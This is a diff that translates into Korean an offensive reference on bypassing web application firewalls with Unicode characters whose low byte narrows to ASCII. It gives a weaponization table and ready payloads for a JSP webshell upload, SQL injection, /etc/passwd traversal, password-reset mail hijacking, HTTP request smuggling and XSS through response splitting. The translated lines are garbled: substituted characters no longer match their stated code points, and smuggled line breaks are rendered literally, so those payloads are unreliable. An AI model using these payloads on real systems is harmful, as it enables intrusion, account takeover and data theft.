@@ -33,7 +33,7 @@ layer.
 
 ```
 View A (string layer: WAF / business validation / logs)
-  sees: 陪 阮 严 灵 瘍 瘊 ...   "harmless Unicode garbage, allow"
+  sees: 배 완 엄 령 양 후 ...   "무해한 유니코드 쓰레기, 허용"
                   |
                   v       silent narrowing somewhere in the call stack
 View B (byte layer: protocol / file system / parser / class loader)
@@ -153,7 +153,7 @@ def ghost(target_byte: int, k: int = 1) -> str:
 
 # 255 candidates per byte, e.g. for '.' (0x2E):
 candidates = [ghost(0x2E, k) for k in range(1, 256)]
-# 阮(U+962E), Ⱦ?-prefixed-..., etc.
+# 완(U+962E), Ⱦ?-prefixed-..., 등.
 ```
 
 ```yak
@@ -161,7 +161,7 @@ candidates = [ghost(0x2E, k) for k in range(1, 256)]
 func ghost(targetByte, k) {
     return string(rune(((k & 0xFF) << 8) | (targetByte & 0xFF)))
 }
-ghostJ = ghost(0x6A, 0x96)   // returns "陪"
+ghostJ = ghost(0x6A, 0x96)   // "배" 반환
 ```
 
 Selection guidance:
@@ -184,42 +184,42 @@ Compact red-team weaponization table. For every byte the attacker actually
 needs, one verified Unicode char is given; substitute another `k` if the WAF
 later learns the example.
 
-| Target byte | Hex  | Used for                              | Ghost char | Code point |
+| 대상 바이트 | Hex  | 용도                              | 고스트 문자 | 코드 포인트 |
 |-------------|------|---------------------------------------|------------|------------|
-| `\t`        | 0x09 | header folding, parser confusion      | `ĉ`        | U+0109     |
-| `\n`        | 0x0A | CRLF injection, log injection         | `瘊`       | U+760A     |
-| `\r`        | 0x0D | CRLF injection, request smuggling     | `瘍`       | U+760D     |
-| ` `         | 0x20 | header break, command separator       | `Ġ`        | U+0120     |
-| `"`         | 0x22 | string break in JSON / quoted-printable | `Ģ`     | U+0122     |
-| `%`         | 0x25 | URL encoding prefix, second decode    | `严`       | U+4E25     |
-| `&`         | 0x26 | parameter separator                   | `Ȧ`        | U+0226     |
-| `'`         | 0x27 | SQL string break                      | `ȧ`        | U+0227     |
-| `(`         | 0x28 | EL/SpEL/OGNL syntax                   | `Ȩ`        | U+0228     |
-| `)`         | 0x29 | EL/SpEL/OGNL syntax                   | `ȩ`        | U+0229     |
-| `.`         | 0x2E | path traversal, extension             | `阮`       | U+962E     |
-| `/`         | 0x2F | path separator                        | `丯`       | U+4E2F     |
-| `0`         | 0x30 | hex digit construction                | `丰`       | U+4E30     |
-| `1`         | 0x31 | hex digit construction                | `失`       | U+5931     |
-| `2`         | 0x32 | hex digit construction                | `甲`       | U+7532     |
-| `3`         | 0x33 | hex digit construction                | `耳`       | U+8033     |
-| `;`         | 0x3B | command separator, header continuation | `Ȼ`       | U+023B     |
-| `<`         | 0x3C | XSS / XML tag start                   | `ȼ`        | U+023C     |
-| `=`         | 0x3D | parameter / header value              | `Ƚ`        | U+023D     |
-| `>`         | 0x3E | XSS / XML tag end                     | `Ⱦ`        | U+023E     |
-| `@`         | 0x40 | Fastjson `@type`, mail address        | `ŀ`        | U+0140     |
-| `a`         | 0x61 | keyword `class`, alphabet             | `ᙡ`        | U+1661     |
-| `c`         | 0x63 | keyword `class`, `cmd`                | `㹣`       | U+3E63     |
-| `e`         | 0x65 | hex digit                             | `来`       | U+6765     |
-| `j`         | 0x6A | extension `.jsp`                      | `陪`       | U+966A     |
-| `l`         | 0x6C | keyword `class`, `closure`            | `౬`        | U+0C6C     |
-| `n`         | 0x6E | keyword `Runtime`, `union`            | `陮`       | U+966E     |
-| `s`         | 0x73 | keyword `class`, `select`             | `⑳`        | U+2473     |
-| `t`         | 0x74 | keyword `Runtime`, `type`             | `Ŵ`        | U+0174     |
-| `u`         | 0x75 | `\u` escape introducer                | `灵`       | U+7075     |
+| `\t`        | 0x09 | 헤더 폴딩, 파서 혼란      | `ĉ`        | U+0109     |
+| `\n`        | 0x0A | CRLF 인젝션, 로그 인젝션         | `사마귀`       | U+760A     |
+| `\r`        | 0x0D | CRLF 인젝션, 요청 스머글링     | `궤양`       | U+760D     |
+| ` `         | 0x20 | 헤더 분리, 명령 구분자       | `Ġ`        | U+0120     |
+| `"`         | 0x22 | JSON / quoted-printable의 문자열 분리 | `Ģ`     | U+0122     |
+| `%`         | 0x25 | URL 인코딩 접두사, 2차 디코딩    | `엄격`       | U+4E25     |
+| `&`         | 0x26 | 매개변수 구분자                   | `Ȧ`        | U+0226     |
+| `'`         | 0x27 | SQL 문자열 분리                      | `ȧ`        | U+0227     |
+| `(`         | 0x28 | EL/SpEL/OGNL 구문                   | `Ȩ`        | U+0228     |
+| `)`         | 0x29 | EL/SpEL/OGNL 구문                   | `ȩ`        | U+0229     |
+| `.`         | 0x2E | 경로 순회, 확장자             | `완`       | U+962E     |
+| `/`         | 0x2F | 경로 구분자                        | `개`       | U+4E2F     |
+| `0`         | 0x30 | 16진수 숫자 구성                | `풍성`       | U+4E30     |
+| `1`         | 0x31 | 16진수 숫자 구성                | `잃음`       | U+5931     |
+| `2`         | 0x32 | 16진수 숫자 구성                | `갑`       | U+7532     |
+| `3`         | 0x33 | 16진수 숫자 구성                | `귀`       | U+8033     |
+| `;`         | 0x3B | 명령 구분자, 헤더 연속 | `Ȼ`       | U+023B     |
+| `<`         | 0x3C | XSS / XML 태그 시작                   | `ȼ`        | U+023C     |
+| `=`         | 0x3D | 매개변수 / 헤더 값              | `Ƚ`        | U+023D     |
+| `>`         | 0x3E | XSS / XML 태그 끝                     | `Ⱦ`        | U+023E     |
+| `@`         | 0x40 | Fastjson `@type`, 메일 주소        | `ŀ`        | U+0140     |
+| `a`         | 0x61 | 키워드 `class`, 알파벳             | `ᙡ`        | U+1661     |
+| `c`         | 0x63 | 키워드 `class`, `cmd`                | `종`       | U+3E63     |
+| `e`         | 0x65 | 16진수 숫자                             | `오다`       | U+6765     |
+| `j`         | 0x6A | 확장자 `.jsp`                      | `동행`       | U+966A     |
+| `l`         | 0x6C | 키워드 `class`, `closure`            | `౬`        | U+0C6C     |
+| `n`         | 0x6E | 키워드 `Runtime`, `union`            | `높음`       | U+966E     |
+| `s`         | 0x73 | 키워드 `class`, `select`             | `⑳`        | U+2473     |
+| `t`         | 0x74 | 키워드 `Runtime`, `type`             | `Ŵ`        | U+0174     |
+| `u`         | 0x75 | `\u` 이스케이프 도입자                | `영`       | U+7075     |
 
-Workflow tip: keep the ASCII `Ŀ`, `ȧ`, `ȼ`, etc. variants for tight HTTP
-header contexts (one byte UTF-8 expansion stays smaller); use CJK like `阮`,
-`陪`, `严` when you want to bias the WAF "this is just text" classifier.
+워크플로 팁: 좁은 HTTP
+헤더 문맥에서는 ASCII `Ŀ`, `ȧ`, `ȼ` 등의 변형을 유지하세요(UTF-8 1바이트 확장이 더 작게 유지됨); WAF의 "이것은 그저 텍스트일 뿐" 분류기를 편향시키고 싶을 때는 `완`,
+`동행`, `엄격` 같은 CJK를 사용하세요.
 
 ---
 
@@ -238,17 +238,16 @@ casts each non-percent character directly to byte, dropping the high 8 bits.
 Payload:
 
 ```
-Content-Disposition: attachment; filename*=UTF-8''1.陪sp
+Content-Disposition: attachment; filename*=UTF-8''1.배sp
 ```
 
-| Stage                  | Filename it sees         |
+| 단계                  | 인식하는 파일명         |
 |------------------------|--------------------------|
-| WAF / extension filter | `1.陪sp` (not `.jsp`, allow) |
-| Tomcat RFC2231 decoder | `陪` -> low byte 0x6A -> `j` |
-| File system            | `1.jsp`                  |
+| WAF / 확장자 필터 | `1.동행sp` (`.jsp` 아님, 허용) |
+| Tomcat RFC2231 디코더 | `동행` -> 하위 바이트 0x6A -> `j` |
+| 파일 시스템            | `1.jsp`                  |
 
-Combine with traversal characters from section 4 (`阮`, `丯`) when the upload
-target directory is fixed but the application accepts a `filename*`.
+업로드 대상 디렉터리는 고정되어 있지만 애플리케이션이 `filename*`을 허용할 때 섹션 4의 경로 탐색 문자(`완`, `개`)와 결합하세요.
 
 ### 5.2 Apache Commons BCEL — ClassLoader RCE (Family A)
 
@@ -297,12 +296,12 @@ that hex digit. The WAF sees gibberish; Jackson reconstructs an ASCII payload.
 Payload (smuggle the digit `1` for a UNION column count):
 
 ```json
-{"q": "\u丰丰耳失 union select 1,2,3 -- "}
+{"q": "\u풍풍이실 union select 1,2,3 -- "}
 ```
 
-| View    | Content                                             |
+| 뷰      | 내용                                                |
 |---------|-----------------------------------------------------|
-| WAF     | `\u丰丰耳失 union select ...` (no leading digit)    |
+| WAF     | `\u풍풍이실 union select ...` (선행 숫자 없음)    |
 | Jackson | `\u0031 union select 1,2,3-- ` -> `1 union select…` |
 
 Pair with [sqli-sql-injection](injection-test.md) for the
@@ -346,7 +345,7 @@ Two combinable tricks:
 Trick 1 — Family A character substitution in path or query:
 
 ```
-/api/v1/data?file=阮丯阮丯etc丯passwd
+`/api/v1/data?file=阮丯阮丯등丯passwd`
                 = ../../etc/passwd at the byte layer
 ```
 
@@ -364,7 +363,7 @@ Either alone bypasses most signature WAFs; combined they survive even
 Spring CVE-2025-41242 chain (`StringUtils.uriDecode` patched in PR #34673):
 
 ```
-input :  阮严灵丰丰甲来
+입력 : 완엄영풍풍갑래
        (.)(%)(u)(0)(0)(2)(e)
 narrow:  .%u002e
 decode:  ..
@@ -385,10 +384,14 @@ user-controlled strings. Internal `ASCIIUtility` does:
 byte b = (byte) ch;           // 16-bit char silently narrowed
 ```
 
-Smuggle CRLF as `瘍瘊`:
+CRLF를 `궤양·사마귀`로 스머글링하세요:
 
 ```
-hacker@evil.com瘍瘊Subject: Password reset code瘍瘊To: target@victim.com瘍瘊瘍瘊Your code is 1234
+hacker@evil.com
+Subject: Password reset code
+To: target@victim.com
+
+Your code is 1234
 ```
 
 | View | What it parses |
@@ -396,9 +399,8 @@ hacker@evil.com瘍瘊Subject: Password reset code瘍瘊To: target@victim.com瘍�
 | Application validation | a single `From` value containing odd CJK |
 | SMTP server            | five separate header lines + body, fully spoofed |
 
-Real impact pattern: Jira-style (CVE-2025-57733) password-reset hijacking,
-Confluence domain allowlist bypass — pair with
-非邮件 CRLF 现场按协议打（`crlf-injection-test.md` 已收成一行）。
+실제 영향 패턴: Jira 스타일(CVE-2025-57733) 비밀번호 재설정 하이재킹,
+Confluence 도메인 허용 목록 우회 — 비이메일 CRLF 현장은 프로토콜에 맞춰 공격하는 방식과 결합하세요(`crlf-injection-test.md`에 한 줄로 정리됨).
 
 ### 5.7 Apache HttpClient `<= 4.5.9` — request smuggling (Family A)
 
@@ -407,7 +409,8 @@ HTTPCLIENT-1974 / HTTPCLIENT-1978: header values pass through
 `\u760D\u760A`.
 
 ```
-X-Auth-Token: 1瘍瘊POST /admin HTTP/1.1\r\nHost: internal\r\nContent-Length: 0\r\n\r\nGET /public HTTP/1.1
+X-Auth-Token: 1
+POST /admin HTTP/1.1\r\nHost: internal\r\nContent-Length: 0\r\n\r\nGET /public HTTP/1.1
 ```
 
 | Hop | Sees |
@@ -426,7 +429,11 @@ Reflection of user input into a response header passes through
 Payload (URL parameter or upstream header):
 
 ```
-Custom: Cu瘍瘊Content-Type: text/html瘍瘊Content-Length: 33瘍瘊瘍瘊<script>alert(1)</script>
+Custom: Cu
+Content-Type: text/html
+Content-Length: 33
+
+<script>alert(1)</script>
 ```
 
 Server emits two logical responses; the second carries an attacker-chosen
@@ -436,16 +443,13 @@ body. Escalates to stored XSS, cache poisoning, and SSO redirect chains.
 
 Same Family A primitive, different sink:
 
-- **Lettuce (Redis client)** — command injection by smuggling `\r\n` into
-  RESP frames; chain to arbitrary `CONFIG SET dir` + `SAVE` for SSRF-to-RCE.
-- **Jodd `FileNameUtil`** — path traversal via `阮` and `丯` because its
-  internal write loop narrows.
-- **XMLWriter** — tag-name injection when an attribute or text node value is
-  pushed through a low-byte writer; XXE / XSS pivot.
-- **ActiveJ HTTP** — CRLF injection identical in shape to 5.7 / 5.8.
-- **Vert.x HTTP body parser** — Family A in `MultipartParser`.
+- **Lettuce (Redis 클라이언트)** — RESP 프레임에 `\r\n`을 스머글링하여 명령 주입; 임의의 `CONFIG SET dir` + `SAVE`로 연쇄하여 SSRF-to-RCE.
+- **Jodd `FileNameUtil`** — 내부 쓰기 루프가 좁아지기 때문에 `완`과 `개`를 통한 경로 탐색.
+- **XMLWriter** — 속성 또는 텍스트 노드 값이 low-byte writer를 통해 전달될 때 태그 이름 주입; XXE / XSS 피벗.
+- **ActiveJ HTTP** — 5.7 / 5.8과 형태가 동일한 CRLF 주입.
+- **Vert.x HTTP body parser** — `MultipartParser`의 Family A.
 
-缺的 ASCII 字用公式 `chr((k<<8)|T)` 自己算（§1 / §3）；完整逐字节两套汉字表已砍。
+빠진 ASCII 문자는 공식 `chr((k<<8)|T)`로 직접 계산하세요(§1 / §3). 전체 바이트 단위의 두 벌 한자 표는 잘라냈습니다.
 
 ---
 
@@ -492,9 +496,9 @@ literal `class`. Substitute via low-byte chars:
 Content-Disposition: form-data; name*="㹣౬ᙡ⑳⑳.module.classLoader.resources..."
 ```
 
-| Component | Char  | Code point | Low byte |
+| 구성 요소 | 문자  | 코드 포인트 | 하위 바이트 |
 |-----------|-------|------------|----------|
-| `c`       | `㹣`  | U+3E63     | 0x63     |
+| `c`       | `종`  | U+3E63     | 0x63     |
 | `l`       | `౬`  | U+0C6C     | 0x6C     |
 | `a`       | `ᙡ`  | U+1661     | 0x61     |
 | `s`       | `⑳`  | U+2473     | 0x73     |
@@ -504,13 +508,16 @@ Springs's parameter-name resolver narrows back to `class`.
 
 ### Spring CVE-2025-41242 — arbitrary file read (Family A + Family B mix)
 
-Already demonstrated in 5.5 above. Payload `阮严灵丰丰甲来` ->
-`.%u002e` -> `..` after decode-after-validation.
+위 5.5에서 이미 입증되었다. 페이로드 `완엄령풍풍갑래` -> `.%u002e` -> 검증 후 디코딩하면 `..`.
 
 ### Jakarta Mail CVE-2025-57733 — Jira-style mail hijack (Family A)
 
 ```
-to=victim@org.com瘍瘊Subject: Reset code瘍瘊To: attacker@evil.com瘍瘊瘍瘊Your code is 1234
+to=victim@org.com
+Subject: Reset code
+To: attacker@evil.com
+
+Your code is 1234
 ```
 
 The mail leaves the company SMTP server with valid SPF / DKIM / DMARC, but
@@ -687,19 +694,19 @@ Blue-team smell tests:
 ghost(T, k) = chr(((k & 0xFF) << 8) | (T & 0xFF))     # avoid k in 0xD8..0xDF
 
 # Tomcat filename* webshell upload
-Content-Disposition: attachment; filename*="UTF-8''shell.陪sp"     # → shell.jsp
+Content-Disposition: attachment; filename*="UTF-8''shell.동행sp"     # → shell.jsp
 
 # BCEL ClassLoader bypass (concept)
 $$BCEL$$<each-byte-of-class-file-wrapped-in-a-Unicode-char>
 
 # Jackson SQLi smuggling
-{"q":"\u丰丰耳失 union select 1,2,3-- "}                          # → "1 union select…"
+{"q":"\u풍풍이실 union select 1,2,3-- "}                          # → "1 union select…"
 
 # Fastjson @type smuggling
 {"\x4_type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://x"}
 
 # Spring URL decode + Jetty %2> folding
-GET /api/data?file=阮丯阮丯etc丯passwd
+`GET /api/data?file=阮丯阮丯etc丯passwd`
 GET /setup/setup-s/%2>%2>/log.jsp
 GET /api?cmd=Ru%6>time
 
@@ -707,16 +714,25 @@ GET /api?cmd=Ru%6>time
 Content-Disposition: form-data; name*="㹣౬ᙡ⑳⑳.module.classLoader..."
 
 # Spring CVE-2025-41242 path read
-GET /resources/阮严灵丰丰甲来/secret.properties                    # → ../%u002e
+GET /resources/완엄령풍풍갑래/secret.properties                    # → ../%u002e
 
 # Angus Mail / Jira mail hijack
-From: hacker@evil.com瘍瘊Subject: Reset瘍瘊To: victim@org.com瘍瘊瘍瘊Your code is 1234
+From: hacker@evil.com
+Subject: 재설정
+To: victim@org.com
+
+인증 코드는 1234입니다
 
 # Apache HttpClient ≤4.5.9 smuggling
-X-Auth-Token: 1瘍瘊POST /admin HTTP/1.1\r\nHost: internal\r\nContent-Length: 0\r\n\r\nGET /public HTTP/1.1
+X-Auth-Token: 1
+POST /admin HTTP/1.1\r\nHost: internal\r\nContent-Length: 0\r\n\r\nGET /public HTTP/1.1
 
 # JDK HttpServer response splitting (CVE-2026-21933)
-?ref=Cu瘍瘊Content-Type:text/html瘍瘊Content-Length:33瘍瘊瘍瘊<script>alert(1)</script>
+?ref=Cu
+Content-Type:text/html
+Content-Length:33
+
+<script>alert(1)</script>
 
 # SAST first-pass grep
 grep -RnE '\(byte\)\s*\w+|& 0[xX][fF][fF]|writeBytes|baos\.write\(\w+\)' src/
